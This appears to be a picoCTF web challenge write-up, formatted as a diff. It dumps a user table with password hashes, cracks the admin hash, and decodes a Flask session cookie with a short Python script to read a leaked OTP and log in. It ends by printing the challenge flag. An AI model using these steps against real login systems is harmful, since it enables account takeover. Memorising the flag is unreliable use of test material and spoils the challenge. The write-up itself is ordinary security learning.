@@ -1,0 +1,195 @@
+/login at first launch
+- normal login page
+- admin:admin failed
+- random:random failed
+
+provided 2 sources: app.py, users.db
+
+no cookies for tampering
+
+snippet from app.py
+//
+@app.route("/")
+def home():
+    if 'username' not in session or session['logged'] == 'false':
+        flash('Please login to access this page', 'red')
+        return redirect(url_for('login'))
+
+    flag = "No flag for you!!"
+    if session.get('username') == 'admin':
+        flag = os.getenv('FLAG')
+
+    return render_template("index.html", flag=flag)
+// we need access to admin acc to get the flag from env
+
+//
+@app.route('/login', methods=['GET', 'POST'])
+def login():
+    if request.method == 'POST':
+        username = request.form['username']
+        password = request.form['password']
+        user = db.get_user_by_username(username)
+        if user and hashlib.sha256(password.encode()).hexdigest() == user['password']:
+            if user['two_fa']:
+                # Generate OTP
+                otp = str(random.randint(1000, 9999))
+                session['otp_secret'] = otp
+                session['otp_timestamp'] = time.time()
+                session['username'] = username
+                session['logged'] = 'false'
+                # send OTP to mail ---
+                return redirect(url_for('two_fa'))
+            else:
+                session['username'] = username
+                session['logged'] = 'true'
+                flash('Login successful!', 'green')
+                return redirect(url_for('home'))
+        else:
+            flash('Invalid username or password', 'red')
+    return render_template('login.html')
+
+// based on the code, it may be possible to skip the 2fa if user['two_fa'] is false
+
+
+//users.db
+$ sqlite3 users.db
+SQLite version 3.53.3 2026-06-26 20:14:12
+Enter ".help" for usage hints.
+sqlite> .tables
+users
+sqlite> SELECT * FROM users;
+╭──┬──────────┬──────────────┬────────────────┬──────╮
+│id│ username │    email     │    password    │two_fa│
+╞══╪══════════╪══════════════╪════════════════╪══════╡
+│ 1│john.doe  │john.doe@nfa. │599a4410e2af69d1│     0│
+│  │          │com           │585f16d82d4b5f0a│      │
+│  │          │              │bf3ad09fa42b9d55│      │
+│  │          │              │d7b7a50671ccf8c1│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 2│jane.smith│jane.smith@nfa│81c68634d1b211e0│     0│
+│  │          │.com          │d5632839f7efc860│      │
+│  │          │              │1c743f1ef0c94da8│      │
+│  │          │              │220e26ab221efff1│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 3│robert.   │robert.jones@ │aaf120fcb16e20e2│     0│
+│  │jones     │nfa.com       │d18e63e668e060b5│      │
+│  │          │              │e4a52c5e0b3f0387│      │
+│  │          │              │77365fe87ca2ccdb│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 4│emily.    │emily.brown@  │9e85668a071a595f│     0│
+│  │brown     │nfa.com       │e9222725bfb591cd│      │
+│  │          │              │aa0d880e3a7c7de1│      │
+│  │          │              │d9ddd3d4b7d08772│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 5│admin     │iamadmin@nfs. │c20fa16907343eef│     1│
+│  │          │com           │642d10f0bdb81bf6│      │
+│  │          │              │29e6aaf6c906f26e│      │
+│  │          │              │abda079ca9e5ab67│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 6│michael.  │michael.davis@│576454d8921440f3│     0│
+│  │davis     │nfa.com       │0609200a7f79073e│      │
+│  │          │              │c5b69ee284f27bbb│      │
+│  │          │              │860620d56416ad94│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 7│linda.    │linda.wilson@ │082a6006d9c87749│     0│
+│  │wilson    │nfa.com       │adff6be260461171│      │
+│  │          │              │b508744a90a45f75│      │
+│  │          │              │abe78d92995485c5│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 8│david.    │david.garcia@ │faa32a09d4798d21│     0│
+│  │garcia    │nfa.com       │486344a140fd0977│      │
+│  │          │              │cbec33fd5b045bca│      │
+│  │          │              │83c04efb364c49d9│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│ 9│jennifer. │jennifer.     │c1488b6d9ed8352a│     0│
+│  │rodriguez │rodriguez@nfa.│64f979506583f33d│      │
+│  │          │com           │80aa4119190f7892│      │
+│  │          │              │bc481e8984c880d0│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│10│christophe│christopher.  │0bf3a14c03e9c703│     0│
+│  │r.williams│williams@nfa. │4b9588a69f828840│      │
+│  │          │com           │fd32bd739c37b613│      │
+│  │          │              │f41c4aecee26e277│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│11│angela.   │angela.       │e64b5893827166e4│     0│
+│  │martinez  │martinez@nfa. │568af8ece105d8c0│      │
+│  │          │com           │839772ae10fba3c1│      │
+│  │          │              │1e77b5fb3c0ef0c6│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│12│kevin.    │kevin.anderson│8bac48021ebd453d│     0│
+│  │anderson  │@nfa.com      │bd876d43fa28c8e3│      │
+│  │          │              │83fc16176fc8b12f│      │
+│  │          │              │a474b01eb9fa4df5│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│13│melissa.  │melissa.thomas│564c89c28d93e848│     0│
+│  │thomas    │@nfa.com      │5b76a41deca21ab2│      │
+│  │          │              │8e60a32c506e479b│      │
+│  │          │              │925f4643722e9f83│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│14│brian.    │brian.jackson@│7fccba2f21675041│     0│
+│  │jackson   │nfa.com       │4443626058128539│      │
+│  │          │              │ef5a8859f7cb20da│      │
+│  │          │              │2b22d8d787ec6fc2│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│15│stephanie.│stephanie.    │64acea3bdefef67d│     0│
+│  │white     │white@nfa.com │65e6a36ee66ac66e│      │
+│  │          │              │85d39931639ea926│      │
+│  │          │              │d1fc98fedd28905b│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│16│eric.     │eric.harris@  │b9590eaeaa254013│     0│
+│  │harris    │nfa.com       │98ebd4b98e10182f│      │
+│  │          │              │4e265f396f23a11e│      │
+│  │          │              │b8fdb18d66a1685c│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│17│michelle. │michelle.     │9b68124e23f3bb70│     0│
+│  │martin    │martin@nfa.com│0682d28d1d750bec│      │
+│  │          │              │95794a193097b595│      │
+│  │          │              │26ef038f810cb34c│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│18│patrick.  │patrick.      │1549f62e486c006c│     0│
+│  │thompson  │thompson@nfa. │bbacee5947c3f681│      │
+│  │          │com           │5a0c5f3ef54c80f1│      │
+│  │          │              │f0b17c2ae9da5866│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│19│nicole.   │nicole.garrett│5647517c88d64c95│     0│
+│  │garrett   │@nfa.com      │170fdb734dc22ba4│      │
+│  │          │              │5e284f219d1266eb│      │
+│  │          │              │14f4d9dd7a099ce3│      │
+├──┼──────────┼──────────────┼────────────────┼──────┤
+│20│joseph.   │joseph.cole@  │49a57175de704a0e│     0│
+│  │cole      │nfa.com       │c2a006746d20d375│      │
+│  │          │              │814581bb35552ce0│      │
+│  │          │              │a0b13683426fd232│      │
+╰──┴──────────┴──────────────┴────────────────┴──────╯
+
+admin:c20fa16907343eef642d10f0bdb81bf629e6aaf6c906f26eabda079ca9e5ab67
+
+based on the sqlite3 table, only admin has a requirement for 2fa which is the target acc.
+
+however, i tried putting in the username and the password but it said not valid. hmm, unsure.
+
+ah noticed the mistake. the password is a sha256 hash. lets crack it
+apple@123 is the password (cracked on crackstation.net)
+
+otp was sent bcs the two_fa is set to true for admin. we cant avoid this bcs we dont have any access to modify the database.
+
+i launched burpsuite and logged in admin again. the session cookie was this
+.eJwty0sKgCAQANC7zDpCS_xdJiQnEfzh2Cq6ey7aPngPpBoCerBwuUQIC9TRDsKz45gopRG_jZiRhssNLFdaGaaYZqvRGxf7AjdhLy7jPM7nWOD9AC6PHDY.apFMCA.GK9kmhxJWwgcPvI2HHNrzAB2NoA
+
+i asked ai what i can this be decoded to and i the response is that this is zlib compressed cookie and encoded using base64
+
+hence i used this script to crack the cookie encoding
+
+//
+import base64, zlib
+
+payload = ".eJwty0sKgCAQANC7zDpCS_xdJiQnEfzh2Cq6ey7aPngPpBoCerBwuUQIC9TRDsKz45gopRG_jZiRhssNLFdaGaaYZqvRGxf7AjdhLy7jPM7nWOD9AC6PHDY.apFMCA.GK9kmhxJWwgcPvI2HHNrzAB2NoA"
+
+print(zlib.decompress(base64.urlsafe_b64decode(payload + "==")))
+//
+
+response
+//b'{"logged":"false","otp_secret":"6694","otp_timestamp":1787907080.982143,"username":"admin"}'
+
+i entered the otp and got the flag
+picoCTF{n0_r4t3_n0_4uth_d4a8be75}
